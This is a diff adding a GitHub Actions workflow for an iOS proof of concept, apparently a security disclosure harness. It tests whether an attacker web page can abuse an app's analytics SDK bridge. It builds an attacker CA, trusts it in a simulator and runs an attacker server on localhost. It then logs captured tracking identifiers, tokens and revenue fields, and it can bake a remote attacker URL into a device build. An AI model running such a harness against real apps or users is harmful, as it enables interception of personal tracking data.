@@ -1,0 +1,111 @@
+name: ios-bridge-poc
+on:
+  workflow_dispatch:
+    inputs:
+      partner_url:
+        description: "Attacker page URL baked into the iPhone build (e.g. a cloudflared https URL + /partner.html)"
+        required: false
+        default: "https://127.0.0.1:8443/partner.html"
+  push:
+    branches: [main]
+
+permissions:
+  contents: read
+
+jobs:
+  simulator:
+    runs-on: macos-15
+    timeout-minutes: 45
+    strategy:
+      fail-fast: false
+      matrix:
+        scenario: [control, attack, attack-optout]
+    steps:
+      - uses: actions/checkout@v4
+      - name: Tools
+        run: brew install xcodegen
+      - name: Generate project and resolve packages (GitHub only)
+        run: |
+          xcodegen generate
+          xcodebuild -resolvePackageDependencies -project BridgePoC.xcodeproj -scheme ShopApp
+          cat BridgePoC.xcodeproj/project.xcworkspace/xcshareddata/swiftpm/Package.resolved || true
+      - name: Block Adjust production hosts (no traffic to Adjust during the PoC)
+        run: |
+          for d in adjust.com adjust.io adjust.world adjust.net.in adjust.cn; do
+            for s in app analytics consent gdpr subscription ssrv; do echo "0.0.0.0 $s.$d" | sudo tee -a /etc/hosts >/dev/null; done
+          done
+          tail -5 /etc/hosts
+      - name: Make attacker TLS cert (CA + leaf for 127.0.0.1)
+        run: |
+          mkdir -p tls && cd tls
+          openssl req -x509 -newkey rsa:2048 -nodes -days 3 -subj "/CN=PoC Attacker CA" -keyout ca.key -out ca.pem \
+            -addext "basicConstraints=critical,CA:TRUE" -addext "keyUsage=critical,keyCertSign,cRLSign"
+          openssl req -newkey rsa:2048 -nodes -subj "/CN=127.0.0.1" -keyout leaf.key -out leaf.csr
+          printf "subjectAltName=IP:127.0.0.1,DNS:localhost\nextendedKeyUsage=serverAuth\n" > ext.cnf
+          openssl x509 -req -in leaf.csr -CA ca.pem -CAkey ca.key -CAcreateserial -days 3 -out leaf.pem -extfile ext.cnf
+      - name: Boot simulator and trust attacker CA
+        run: |
+          UDID=$(xcrun simctl list devices available -j | python3 -c "import json,sys;d=json.load(sys.stdin)['devices'];print([x['udid'] for k,v in d.items() if 'iOS' in k for x in v if x['name'].startswith('iPhone')][-1])")
+          echo "UDID=$UDID" >> $GITHUB_ENV
+          xcrun simctl erase $UDID
+          xcrun simctl boot $UDID
+          xcrun simctl bootstatus $UDID -b
+          xcrun simctl keychain $UDID add-root-cert tls/ca.pem
+      - name: Start attacker server
+        run: |
+          mkdir -p evidence
+          FLAG=""; [ "${{ matrix.scenario }}" = "control" ] && FLAG="--control"
+          nohup python3 server/attacker_server.py --cert tls/leaf.pem --key tls/leaf.key --port 8443 \
+            --log evidence/attacker_requests.jsonl $FLAG > evidence/attacker_server_stdout.log 2>&1 &
+          sleep 2; curl -sk https://127.0.0.1:8443/pagelog?m=selftest -o /dev/null -w "%{http_code}\n"
+      - name: Record video and device log, run the user flow
+        run: |
+          TEST=testUserFlow; [ "${{ matrix.scenario }}" = "attack-optout" ] && TEST=testOptedOutUserFlow
+          xcrun simctl io $UDID recordVideo --codec=h264 evidence/screen.mp4 & VPID=$!
+          xcrun simctl spawn $UDID log stream --level debug --style compact \
+            --predicate 'process == "ShopApp" OR process == "MobileSafari"' > evidence/device.log 2>&1 & LPID=$!
+          set +e
+          xcodebuild test -project BridgePoC.xcodeproj -scheme ShopApp \
+            -destination "id=$UDID" -only-testing:ShopAppUITests/ShopAppUITests/$TEST \
+            -resultBundlePath evidence/result.xcresult | tee evidence/xcodebuild.log | tail -40
+          RC=$?
+          kill -INT $VPID; sleep 3; kill $LPID
+          echo "xcodebuild rc=$RC"
+      - name: Summarise what the attacker server received
+        if: always()
+        run: |
+          python3 - <<'PY'
+          import json
+          rows=[json.loads(l) for l in open('evidence/attacker_requests.jsonl')] if __import__('os').path.exists('evidence/attacker_requests.jsonl') else []
+          out=[]
+          for r in rows:
+              b=r.get('body') if isinstance(r.get('body'),dict) else {}
+              keep={k:b.get(k) for k in ['app_token','environment','event_token','revenue','currency','callback_params','transaction_id','idfv','idfa','ios_uuid','primary_dedupe_token','tracking_enabled','created_at'] if k in b}
+              out.append({'t':r['t'],'method':r['method'],'path':r['path'],'has_authorization_header':'Authorization' in r['headers'] or 'authorization' in r['headers'],'fields':keep})
+          open('evidence/summary.json','w').write(json.dumps(out,indent=1))
+          print(json.dumps(out,indent=1))
+          PY
+          grep -i "Open deep link\|Unable to open deep link\|Adjust\]" evidence/device.log | head -80 > evidence/device_adjust_excerpt.log || true
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: evidence-${{ matrix.scenario }}
+          path: evidence/
+
+  iphone-ipa:
+    runs-on: macos-15
+    timeout-minutes: 30
+    steps:
+      - uses: actions/checkout@v4
+      - run: brew install xcodegen && xcodegen generate
+      - name: Build unsigned device app
+        run: |
+          xcodebuild -project BridgePoC.xcodeproj -scheme ShopApp -configuration Debug -sdk iphoneos \
+            -derivedDataPath build PARTNER_URL="${{ github.event.inputs.partner_url || 'https://127.0.0.1:8443/partner.html' }}" \
+            CODE_SIGNING_ALLOWED=NO CODE_SIGNING_REQUIRED=NO CODE_SIGN_IDENTITY="" build | tail -20
+          mkdir -p Payload && cp -R build/Build/Products/Debug-iphoneos/ShopApp.app Payload/
+          zip -qry ShopApp-unsigned.ipa Payload
+      - uses: actions/upload-artifact@v4
+        with:
+          name: ShopApp-unsigned-ipa
+          path: ShopApp-unsigned.ipa
